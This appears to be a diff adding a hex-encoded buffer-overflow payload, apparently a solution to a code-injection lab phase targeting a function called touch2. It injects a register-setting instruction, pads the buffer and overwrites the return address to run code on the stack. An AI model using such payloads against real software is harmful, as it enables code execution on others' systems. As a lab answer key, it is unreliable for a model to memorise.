@@ -1,0 +1,6 @@
+48 c7 c7 54 8c ce 7a     /* movq $0x7ace8c54, %rdi */
+c3                       /* ret */
+00 00 00 00 00 00 00 00  /* Buffer: 24 - 8 = 16 bytes */
+00 00 00 00 00 00 00 00
+90 f4 60 55 00 00 00 00  /* Return address @ 0x5560f490 */
+5d 1c 40 00 00 00 00 00  /* Return target @ touch2 (0x401c5d) */
